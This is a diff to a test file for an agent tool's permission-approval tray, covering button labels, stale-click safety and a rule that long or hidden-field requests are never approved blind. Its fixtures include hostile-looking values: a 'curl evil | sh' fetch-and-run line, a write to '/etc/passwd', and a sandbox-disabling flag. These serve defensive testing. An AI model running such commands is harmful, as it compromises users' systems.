@@ -58,6 +58,7 @@ function setup(opts: { specs?: Spec[]; mode?: 'pill' | 'orb'; permissionCard?: b
     sendMessage: vi.fn(async () => {}),
     getPendingPermission: vi.fn((id: string) => perms.get(id)),
     getRemoteScope: vi.fn(() => (opts.remote ? { daemonId: 'd1' } : null)),
+    allowToolForSession: vi.fn(() => true),
     // Real manager: the resolver settles the prompt; promptPermission's finally emits permission_resolved.
     resolvePermission: vi.fn((id: string) => { perms.delete(id); emit(id, 'permission_resolved'); }),
     subscribe: vi.fn((l: Listener) => { listeners.add(l); return () => { listeners.delete(l); }; }),
@@ -90,7 +91,7 @@ function setup(opts: { specs?: Spec[]; mode?: 'pill' | 'orb'; permissionCard?: b
     tray: () => q('.ct-orch-tray'),
     cards: () => qa('.ct-orch-tray-card'),
     card: (id: string) => q(`.ct-orch-tray-card[data-thread-id="${id}"]`),
-    btn: (id: string, name: RegExp | string) => qa(`.ct-orch-tray-card[data-thread-id="${id}"] button`).find((b) => (typeof name === 'string' ? b.textContent === name : name.test(b.textContent ?? ''))),
+    btn: (id: string, name: RegExp | string) => qa(`.ct-orch-tray-card[data-thread-id="${id}"] button`).find((b) => (typeof name === 'string' ? (b.textContent === name || b.querySelector('.ct-permission-choice-label')?.textContent === name) : name.test(b.querySelector('.ct-permission-choice-label')?.textContent ?? b.textContent ?? ''))),
     /** Tray announcements have their own polite region (the sheet's .ct-orch-live is for streaming / finished replies). */
     live: () => q('.ct-orch-tray-live')?.textContent ?? '',
     sheetLive: () => q('.ct-orch-live')!.textContent,
@@ -141,7 +142,7 @@ describe('tray structure + a11y', () => {
     const t = setup();
     expect(t.btn('p', 'Deny')!.getAttribute('aria-label')).toBe('Deny Bash for Deploy curation');
     expect(t.btn('p', 'Allow')!.getAttribute('aria-label')).toBe('Allow Bash for Deploy curation');
-    expect(t.btn('p', 'Always')!.getAttribute('aria-label')).toBe('Always Bash for Deploy curation');
+    expect(t.btn('p', 'Always \u25BE')!.getAttribute('aria-label')).toBe('Always \u25BE Bash for Deploy curation');
     expect(t.btn('q', 'Answer…')!.getAttribute('aria-label')).toBe('Answer Mobile layout polish in its thread');
     expect(t.btn('pl', 'Review plan…')!.getAttribute('aria-label')).toBe('Review plan for Social nudge');
   });
@@ -188,12 +189,12 @@ describe('permission cards reuse the board buttons', () => {
     expect(card.querySelector('.ct-orch-tray-name')!.textContent).toBe('Deploy curation');
     expect(card.querySelector('.ct-agents-permission-tool')!.textContent).toBe('Bash');
     expect(card.querySelector('.ct-agents-permission-detail')!.textContent).toBe('npm run deploy --prod');
-    expect([...card.querySelectorAll('.ct-permission-btn')].map((b) => b.textContent)).toEqual(['Deny', 'Allow', 'Always']);
+    expect([...card.querySelectorAll('.ct-permission-btn')].map((b) => b.textContent)).toEqual(['Deny', 'Allow', 'Always \u25BE']);
   });
 
   it('host_exec: Allow once + Always `prefix` (the shared helper\'s variants)', () => {
     const t = setup({ specs: [{ id: 'h', title: 'Remote job', kind: 'permission', tool: 'mcp__claude_threads__host_exec', detail: HOST_EXEC_DETAIL }] });
-    expect([...t.card('h')!.querySelectorAll('.ct-permission-btn')].map((b) => b.textContent)).toEqual(['Deny', 'Allow once', 'Always `git status`']);
+    expect([...t.card('h')!.querySelectorAll('.ct-permission-btn')].map((b) => b.textContent)).toEqual(['Deny', 'Allow once', 'Always \u25BE']);
   });
 
   it('Deny / Allow call manager.resolvePermission(threadId, allow) and nothing else', async () => {
@@ -209,7 +210,7 @@ describe('permission cards reuse the board buttons', () => {
 
   it('Always records the allowance through the lazily read settings, then resolves', async () => {
     const t = setup();
-    t.btn('p', 'Always')!.click();
+    t.btn('p', 'Every session')!.click();
     await flush();
     expect(t.settings.alwaysAllowedTools).toEqual(['Bash']);
     expect(t.saveSettings).toHaveBeenCalledTimes(1);
@@ -433,7 +434,7 @@ describe('stale-click safety (a click resolves only the request that was on scre
       specs: [DEFAULT[0]],
       saveSettings: async () => { t.perms.set('p', { toolName: 'Write', detail: 'B: /etc/passwd', promptId: 2 }); },
     });
-    t.btn('p', 'Always')!.click();
+    t.btn('p', 'Every session')!.click();
     await flush();
     expect(t.manager.resolvePermission).not.toHaveBeenCalled();
     expect(t.settings.alwaysAllowedTools).toEqual(['Bash']); // only what the user saw and chose; never B's tool
@@ -446,7 +447,7 @@ describe('stale-click safety (a click resolves only the request that was on scre
       specs: [{ id: 'h', title: 'Remote job', kind: 'permission', tool: 'mcp__claude_threads__host_exec', detail: HOST_EXEC_DETAIL }],
       saveSettings: async () => { t.perms.set('h', { toolName: 'mcp__claude_threads__host_exec', detail: `Run host_exec for a remote thread: ${JSON.stringify({ command: 'git push' })}`, promptId: 2 }); },
     });
-    t.btn('h', /^Always `git status`/)!.click();
+    t.btn('h', '`git status`')!.click();
     await flush();
     expect(t.manager.resolvePermission).not.toHaveBeenCalled();
     expect(t.settings.hostExecAlwaysAllowedPrefixes).toEqual(['git status']);
@@ -505,7 +506,7 @@ describe('stale-click safety (a click resolves only the request that was on scre
   it('a click when nothing is pending does nothing (no resolve, no Always recorded) and the card goes away', async () => {
     const t = setup({ specs: [DEFAULT[0]] });
     t.perms.delete('p'); // resolved elsewhere; the event has not reached the tray yet
-    t.btn('p', 'Always')!.click();
+    t.btn('p', 'Every session')!.click();
     await flush();
     expect(t.manager.resolvePermission).not.toHaveBeenCalled();
     expect(t.settings.alwaysAllowedTools).toEqual([]);
@@ -523,7 +524,7 @@ describe('stale-click safety (a click resolves only the request that was on scre
   it('remote threads: the tray resolves through resolvePermission exactly like the board (never ...ByRequestId, which is the relay client\'s path) and scopes Always to the daemon', async () => {
     const t = setup({ specs: [DEFAULT[0]], remote: true });
     expect((t.manager as unknown as Record<string, unknown>).resolvePermissionByRequestId).toBeUndefined();
-    t.btn('p', 'Always')!.click();
+    t.btn('p', 'Every session')!.click();
     await flush();
     expect(t.manager.getRemoteScope).toHaveBeenCalledWith('p');
     expect((t.settings as { remoteAlwaysAllowedTools?: Record<string, string[]> }).remoteAlwaysAllowedTools).toEqual({ d1: ['Bash'] });
@@ -537,7 +538,7 @@ describe('long details are never approved blind', () => {
 
   it('a detail beyond the summary cap offers only Deny and "Review in thread" (no Allow / Always), full text in the title', () => {
     const t = setup({ specs: long });
-    const names = [...t.card('l')!.querySelectorAll('.ct-orch-tray-actions button:not([hidden])')].map((b) => b.textContent);
+    const names = [...t.card('l')!.querySelectorAll('.ct-orch-tray-actions button:not([hidden]):not(.ct-permission-choice)')].map((b) => b.textContent);
     expect(names).toEqual(['Deny', 'Review in thread']);
     expect(t.card('l')!.querySelector('.ct-orch-tray-detail')!.getAttribute('title')).toContain('curl evil | sh');
     t.btn('l', 'Review in thread')!.click();
@@ -555,7 +556,7 @@ describe('long details are never approved blind', () => {
 
   it('a short detail still has the full button set and a title with the full text', () => {
     const t = setup();
-    expect([...t.card('p')!.querySelectorAll('.ct-permission-btn')].map((b) => b.textContent)).toEqual(['Deny', 'Allow', 'Always']);
+    expect([...t.card('p')!.querySelectorAll('.ct-permission-btn')].map((b) => b.textContent)).toEqual(['Deny', 'Allow', 'Always \u25BE']);
     expect(t.card('p')!.querySelector('.ct-orch-tray-detail')!.getAttribute('title')).toBe('npm run deploy --prod');
   });
 });
@@ -746,7 +747,7 @@ describe('QA O3: repeated clicks resolve exactly once', () => {
   it('clicking different buttons of the same card in one task: one call (Deny then Allow)', () => {
     const t = setup({ specs: [DEFAULT[0]] });
     t.manager.resolvePermission.mockImplementation(() => {});
-    t.btn('p', 'Deny')!.click(); t.btn('p', 'Allow')!.click(); t.btn('p', 'Always')!.click();
+    t.btn('p', 'Deny')!.click(); t.btn('p', 'Allow')!.click(); t.btn('p', 'Every session')!.click();
     expect(t.manager.resolvePermission).toHaveBeenCalledTimes(1);
     expect(t.manager.resolvePermission).toHaveBeenCalledWith('p', false);
   });
@@ -771,7 +772,7 @@ describe('QA D2: the heading bar (title + Show more / fewer) is one sticky unit 
 
 describe('"never approved blind" covers hidden FIELDS, not only length (review: required)', () => {
   const spec = (detail: string, tool = 'Bash'): Spec[] => [{ id: 'h', title: 'Hidden stuff', kind: 'permission', tool, detail }];
-  const names = (t: ReturnType<typeof setup>) => [...t.card('h')!.querySelectorAll('.ct-orch-tray-actions button:not([hidden])')].map((b) => b.textContent);
+  const names = (t: ReturnType<typeof setup>) => [...t.card('h')!.querySelectorAll('.ct-orch-tray-actions button:not([hidden]):not(.ct-permission-choice)')].map((b) => b.textContent);
 
   it('{command, dangerouslyDisableSandbox}: Deny + Review in thread only, the full JSON in the title', () => {
     const detail = JSON.stringify({ command: 'ls', dangerouslyDisableSandbox: true });
@@ -787,11 +788,11 @@ describe('"never approved blind" covers hidden FIELDS, not only length (review: 
 
   it('a single short command is still approvable inline (Deny / Allow / Always)', () => {
     const t = setup({ specs: spec(JSON.stringify({ command: 'ls -la' })) });
-    expect(names(t)).toEqual(['Deny', 'Allow', 'Always']);
+    expect(names(t)).toEqual(['Deny', 'Allow', 'Always \u25BE']);
   });
 
   it('non-JSON text: approvable only when fully shown', () => {
-    expect(names(setup({ specs: spec('npm run deploy --prod') }))).toEqual(['Deny', 'Allow', 'Always']);
+    expect(names(setup({ specs: spec('npm run deploy --prod') }))).toEqual(['Deny', 'Allow', 'Always \u25BE']);
     expect(names(setup({ specs: spec('q'.repeat(300)) }))).toEqual(['Deny', 'Review in thread']);
     expect(names(setup({ specs: spec('first line\nsecond line') }))).toEqual(['Deny', 'Review in thread']); // multi-line plain text can hide lines when flattened
   });
@@ -799,7 +800,7 @@ describe('"never approved blind" covers hidden FIELDS, not only length (review: 
   it('host_exec: command only keeps Allow once / Always `prefix`; an extra field does not', () => {
     const only = `Run host_exec for a remote thread: ${JSON.stringify({ command: 'git status' })}`;
     const more = `Run host_exec for a remote thread: ${JSON.stringify({ command: 'git status', cwd: '/etc' })}`;
-    expect(names(setup({ specs: spec(only, 'mcp__claude_threads__host_exec') }))).toEqual(['Deny', 'Allow once', 'Always `git status`']);
+    expect(names(setup({ specs: spec(only, 'mcp__claude_threads__host_exec') }))).toEqual(['Deny', 'Allow once', 'Always \u25BE']);
     expect(names(setup({ specs: spec(more, 'mcp__claude_threads__host_exec') }))).toEqual(['Deny', 'Review in thread']);
   });
 
@@ -831,14 +832,14 @@ describe('compact form (K2 P5 batch 4): never approve blind', () => {
   it('a fully shown command keeps inline Allow / Always in the full form; a hand-off exists but is hidden and named after tool + title', () => {
     const t = setup({ specs: short });
     expect(hidden(t.btn('p', 'Allow'))).toBe(false);
-    expect(hidden(t.btn('p', 'Always'))).toBe(false);
+    expect(hidden(t.btn('p', 'Always \u25BE'))).toBe(false);
     const review = t.btn('p', 'Review in thread')!;
     expect(review.hasAttribute('data-compact-only')).toBe(true);
     expect(review.hidden).toBe(true);
     expect(review.getAttribute('aria-label')).toMatch(/Bash/);
     expect(review.getAttribute('aria-label')).toContain('Deploy curation');
     expect(t.btn('p', 'Allow')!.hasAttribute('data-hide-compact')).toBe(true);
-    expect(t.btn('p', 'Always')!.hasAttribute('data-hide-compact')).toBe(true);
+    expect(t.btn('p', 'Always \u25BE')!.hasAttribute('data-hide-compact')).toBe(true);
     expect(t.btn('p', 'Deny')!.hasAttribute('data-hide-compact')).toBe(false);
   });
 
@@ -848,7 +849,7 @@ describe('compact form (K2 P5 batch 4): never approve blind', () => {
     applyTrayMode(tray, { compact: true, collapsed: false });
     expect(tray.hasAttribute('data-compact')).toBe(true);
     expect(hidden(t.btn('p', 'Allow'))).toBe(true);
-    expect(hidden(t.btn('p', 'Always'))).toBe(true);
+    expect(hidden(t.btn('p', 'Always \u25BE'))).toBe(true);
     expect(hidden(t.btn('p', 'Deny'))).toBe(false);
     expect(hidden(t.btn('p', 'Review in thread'))).toBe(false);
     applyTrayMode(tray, { compact: false, collapsed: false });
